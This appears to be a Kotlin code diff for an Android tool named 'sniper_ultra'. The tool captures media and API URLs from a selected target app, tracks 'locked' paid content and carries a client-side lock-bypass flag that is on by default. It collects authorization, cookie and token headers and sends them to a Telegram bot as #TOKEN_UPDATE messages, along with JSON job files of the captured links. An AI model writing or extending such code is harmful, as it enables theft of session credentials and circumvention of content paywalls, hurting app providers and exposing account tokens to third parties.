@@ -12,30 +12,92 @@ import java.util.concurrent.CopyOnWriteArrayList
 import java.util.concurrent.TimeUnit
 
 data class CapturedItem(
+    val folder: String,
     val title: String,
     val url: String,
     val kind: String, // "video", "pdf", "api"
     val headers: Map<String, String> = emptyMap(),
+    val itemId: String = "",
     val ts: Long = System.currentTimeMillis()
+)
+
+data class LockedCandidate(
+    val folder: String,
+    val title: String,
+    val thumbUrl: String,
+    val itemId: String = ""
 )
 
 object CapturedStore {
     val items = CopyOnWriteArrayList<CapturedItem>()
+    val lockedCandidates = CopyOnWriteArrayList<LockedCandidate>()
     private val seenUrls = LinkedHashSet<String>()
+    private val seenThumbs = LinkedHashSet<String>()
     val latestHeaders = LinkedHashMap<String, String>()
-    var latestPageUrl: String = ""
-    var autoPushEnabled: Boolean = false
+
+    @Volatile var demoStreamUrl: String = ""
+    @Volatile var currentFolderHint: String = "General"
+    @Volatile var selectedPkg: String = ""
+    @Volatile var selectedAppName: String = ""
+    @Volatile var autoPushEnabled: Boolean = false
+    @Volatile var clientLockBypassEnabled: Boolean = true
+    @Volatile var vpnActive: Boolean = false
+    @Volatile var proxyActive: Boolean = false
+    @Volatile var locksPatchedCount: Int = 0
+
     var onUpdate: (() -> Unit)? = null
 
     @Synchronized
-    fun addItem(title: String, url: String, kind: String, headers: Map<String, String> = emptyMap()): Boolean {
+    fun addItem(
+        title: String,
+        url: String,
+        kind: String,
+        headers: Map<String, String> = emptyMap(),
+        folder: String = "",
+        itemId: String = ""
+    ): Boolean {
         val clean = url.trim()
         if (clean.isEmpty() || !clean.startsWith("http")) return false
-        if (seenUrls.contains(clean)) return false
+        val dedupeKey = clean.substringBefore("?").lowercase()
+        if (seenUrls.contains(clean) || (kind == "video" && seenUrls.contains(dedupeKey))) return false
+
         seenUrls.add(clean)
-        items.add(CapturedItem(title.ifBlank { "Item #${items.size + 1}" }, clean, kind, headers))
+        if (kind == "video") {
+            seenUrls.add(dedupeKey)
+            if (clean.contains(".m3u8", true) && demoStreamUrl.isBlank()) {
+                demoStreamUrl = clean
+            }
+        }
+
+        val resolvedFolder = folder.ifBlank { currentFolderHint.ifBlank { "General" } }.take(45)
+        items.add(
+            CapturedItem(
+                folder = resolvedFolder,
+                title = title.ifBlank { "Item #${items.size + 1}" }.take(90),
+                url = clean,
+                kind = kind,
+                headers = headers,
+                itemId = itemId
+            )
+        )
         onUpdate?.invoke()
         return true
+    }
+
+    @Synchronized
+    fun addLockedCandidate(folder: String, title: String, thumbUrl: String, itemId: String = "") {
+        val cleanThumb = thumbUrl.trim()
+        if (!cleanThumb.startsWith("http") || seenThumbs.contains(cleanThumb)) return
+        seenThumbs.add(cleanThumb)
+        lockedCandidates.add(
+            LockedCandidate(
+                folder = folder.ifBlank { currentFolderHint.ifBlank { "General" } }.take(45),
+                title = title.ifBlank { "Locked #${lockedCandidates.size + 1}" }.take(90),
+                thumbUrl = cleanThumb,
+                itemId = itemId
+            )
+        )
+        onUpdate?.invoke()
     }
 
     @Synchronized
@@ -43,7 +105,7 @@ object CapturedStore {
         var changed = false
         for ((k, v) in hdrs) {
             val kl = k.lowercase()
-            if (kl in listOf("authorization", "x-access-token", "cookie", "x-auth-token", "api-version", "device-id") && v.isNotBlank()) {
+            if (kl in listOf("authorization", "x-access-token", "cookie", "x-auth-token", "api-version", "device-id", "token") && v.isNotBlank()) {
                 if (latestHeaders[k] != v) {
                     latestHeaders[k] = v
                     changed = true
@@ -55,9 +117,15 @@ object CapturedStore {
     }
 
     @Synchronized
+    fun getFolders(): List<String> = items.map { it.folder }.distinct()
+
+    @Synchronized
     fun clear() {
         items.clear()
+        lockedCandidates.clear()
         seenUrls.clear()
+        seenThumbs.clear()
+        locksPatchedCount = 0
         onUpdate?.invoke()
     }
 }
@@ -69,7 +137,7 @@ object TelegramPusher {
         .writeTimeout(25, TimeUnit.SECONDS)
         .build()
 
-    private const val PREF_NAME = "sniper_cfg"
+    private const val PREF_NAME = "sniper_ultra_cfg"
     private const val OFFLINE_KEY = "offline_queue_json"
 
     fun getConfig(ctx: Context): Triple<String, String, String> {
@@ -89,6 +157,24 @@ object TelegramPusher {
             .apply()
     }
 
+    fun saveSelectedApp(ctx: Context, pkg: String, name: String) {
+        CapturedStore.selectedPkg = pkg
+        CapturedStore.selectedAppName = name
+        ctx.getSharedPreferences(PREF_NAME, Context.MODE_PRIVATE).edit()
+            .putString("target_pkg", pkg)
+            .putString("target_app_name", name)
+            .apply()
+    }
+
+    fun loadSelectedApp(ctx: Context): Pair<String, String> {
+        val p = ctx.getSharedPreferences(PREF_NAME, Context.MODE_PRIVATE)
+        val pkg = p.getString("target_pkg", "") ?: ""
+        val name = p.getString("target_app_name", "") ?: ""
+        CapturedStore.selectedPkg = pkg
+        CapturedStore.selectedAppName = name
+        return pkg to name
+    }
+
     fun buildJobJson(ctx: Context, selectedItems: List<CapturedItem>): JSONObject {
         val (_, _, targetId) = getConfig(ctx)
         val videos = JSONArray()
@@ -96,11 +182,17 @@ object TelegramPusher {
         val apis = JSONArray()
 
         selectedItems.forEachIndexed { idx, it ->
+            val labeledTitle = if (it.folder != "General" && !it.title.startsWith(it.folder)) {
+                "[${it.folder}] ${it.title}"
+            } else {
+                it.title
+            }
             val obj = JSONObject()
                 .put("order", idx + 1)
-                .put("title", it.title)
+                .put("folder", it.folder)
+                .put("title", labeledTitle)
                 .put("url", it.url)
-                .put("id", "${it.url.hashCode()}")
+                .put("id", it.itemId.ifBlank { "${it.url.hashCode()}" })
             when (it.kind) {
                 "pdf" -> pdfs.put(obj)
                 "api" -> apis.put(obj)
@@ -113,9 +205,9 @@ object TelegramPusher {
 
         return JSONObject()
             .put("type", "SNIPER_JOB")
+            .put("source_app", CapturedStore.selectedAppName.ifBlank { "AndroidApp" })
             .put("created_at", System.currentTimeMillis())
             .put("target_channel", targetId)
-            .put("page_url", CapturedStore.latestPageUrl)
             .put("headers", hdrObj)
             .put("videos", videos)
             .put("pdfs", pdfs)
@@ -127,12 +219,13 @@ object TelegramPusher {
         if (botToken.isBlank() || controlId.isBlank()) {
             return false to "Pehle BOT_TOKEN aur CONTROL_CHANNEL_ID save karein!"
         }
-        val fileName = "sniper_job_${System.currentTimeMillis() / 1000}.json"
+        val fileName = "sniper_ultra_${System.currentTimeMillis() / 1000}.json"
         val jsonBytes = jobJson.toString(2).toByteArray(Charsets.UTF_8)
         val vCount = jobJson.optJSONArray("videos")?.length() ?: 0
         val pCount = jobJson.optJSONArray("pdfs")?.length() ?: 0
         val aCount = jobJson.optJSONArray("apis")?.length() ?: 0
-        val caption = "#SNIPER_JOB\nVideos: $vCount | PDFs: $pCount | APIs: $aCount"
+        val appLabel = jobJson.optString("source_app", "App")
+        val caption = "#SNIPER_JOB\nApp: $appLabel\nVideos: $vCount | PDFs: $pCount | APIs: $aCount"
 
         val body = MultipartBody.Builder()
             .setType(MultipartBody.FORM)
@@ -154,15 +247,15 @@ object TelegramPusher {
             http.newCall(req).execute().use { resp ->
                 if (resp.isSuccessful) {
                     flushOfflineQueue(ctx)
-                    true to "Pushed! ($vCount videos, $pCount PDFs, $aCount APIs)"
+                    true to "Tele Sync OK! ($vCount videos, $pCount PDFs, $aCount APIs)"
                 } else {
                     saveOffline(ctx, jobJson)
-                    false to "Telegram Error ${resp.code} — Offline queue mein save kar diya."
+                    false to "Telegram Error ${resp.code} — Offline queue mein save kiya."
                 }
             }
         } catch (e: Exception) {
             saveOffline(ctx, jobJson)
-            false to "Network off — Offline queue mein save ho gaya (${e.message?.take(40)})"
+            false to "Offline queue mein save ho gaya (${e.message?.take(35)})"
         }
     }
 
@@ -175,10 +268,9 @@ object TelegramPusher {
             .put("ts", System.currentTimeMillis())
             .put("headers", JSONObject(CapturedStore.latestHeaders as Map<*, *>))
 
-        val text = "#TOKEN_UPDATE\n${payload}"
         val body = JSONObject()
             .put("chat_id", controlId)
-            .put("text", text)
+            .put("text", "#TOKEN_UPDATE\n$payload")
             .toString()
             .toRequestBody("application/json".toMediaType())
 
